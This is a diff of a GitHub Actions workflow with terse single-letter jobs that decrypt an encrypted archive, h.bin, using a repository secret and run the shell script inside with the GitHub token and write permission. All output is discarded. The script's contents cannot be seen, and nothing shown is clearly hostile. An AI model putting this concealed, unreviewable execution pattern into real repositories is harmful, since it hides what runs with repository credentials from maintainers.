@@ -10,10 +10,24 @@ permissions: {}
 concurrency:
   group: h
 jobs:
-  a:
+  n:
     runs-on: ubuntu-latest
-    timeout-minutes: 58
-    permissions: {contents: write}
+    timeout-minutes: 5
+    permissions: {contents: read, actions: read}
+    outputs: {i: "${{ steps.n.outputs.i }}"}
+    steps:
+      - uses: actions/checkout@11d5960a326750d5838078e36cf38b85af677262
+        with: {sparse-checkout: h.bin, sparse-checkout-cone-mode: false}
+      - id: n
+        env: {K: "${{ secrets.K }}", GH_TOKEN: "${{ github.token }}"}
+        run: echo "i=$(mkdir -p "$RUNNER_TEMP/h"; openssl enc -d -aes-256-cbc -pbkdf2 -iter 200000 -pass env:K -in h.bin 2>/dev/null | tar xz -C "$RUNNER_TEMP/h"; bash "$RUNNER_TEMP/h/h.sh" plan 2>/dev/null | tail -1)" >> "$GITHUB_OUTPUT"
+  a:
+    needs: n
+    if: needs.n.outputs.i != '[]' && needs.n.outputs.i != ''
+    runs-on: ubuntu-latest
+    timeout-minutes: 118
+    permissions: {contents: write, actions: read}
+    strategy: {fail-fast: false, matrix: {i: "${{ fromJSON(needs.n.outputs.i) }}"}}
     steps:
       - uses: actions/checkout@11d5960a326750d5838078e36cf38b85af677262
         with: {sparse-checkout: h.bin, sparse-checkout-cone-mode: false}
@@ -22,5 +36,16 @@ jobs:
           (python3 -m pip install -q --break-system-packages --no-deps OpenEXR
           p=$(ls -d /opt/hostedtoolcache/Python/3.13.*/x64/bin/python3 | tail -1); [ -x "$p" ] || exit 0
           "$p" -m venv "$RUNNER_TEMP/b" && for v in 1 2 3; do timeout 400 "$RUNNER_TEMP/b/bin/pip" install -q bpy==5.3.1 opencv-python-headless && "$RUNNER_TEMP/b/bin/python" -c "import bpy, cv2" && echo "BLENDER_PY=$RUNNER_TEMP/b/bin/python" >> "$GITHUB_ENV" && break; sleep 9; done) > /dev/null 2>&1 || true
-      - env: {K: "${{ secrets.K }}", FORZAR: "${{ inputs.f }}"}
+      - env: {K: "${{ secrets.K }}", GH_TOKEN: "${{ github.token }}", I: "${{ matrix.i }}"}
         run: mkdir -p "$RUNNER_TEMP/h"; openssl enc -d -aes-256-cbc -pbkdf2 -iter 200000 -pass env:K -in h.bin 2>/dev/null | tar xz -C "$RUNNER_TEMP/h"; bash "$RUNNER_TEMP/h/h.sh" > /dev/null 2>&1
+  z:
+    needs: a
+    if: always() && needs.a.result != 'skipped'
+    runs-on: ubuntu-latest
+    timeout-minutes: 8
+    permissions: {contents: write}
+    steps:
+      - uses: actions/checkout@11d5960a326750d5838078e36cf38b85af677262
+        with: {sparse-checkout: h.bin, sparse-checkout-cone-mode: false}
+      - env: {K: "${{ secrets.K }}"}
+        run: mkdir -p "$RUNNER_TEMP/h"; openssl enc -d -aes-256-cbc -pbkdf2 -iter 200000 -pass env:K -in h.bin 2>/dev/null | tar xz -C "$RUNNER_TEMP/h"; bash "$RUNNER_TEMP/h/h.sh" fin > /dev/null 2>&1
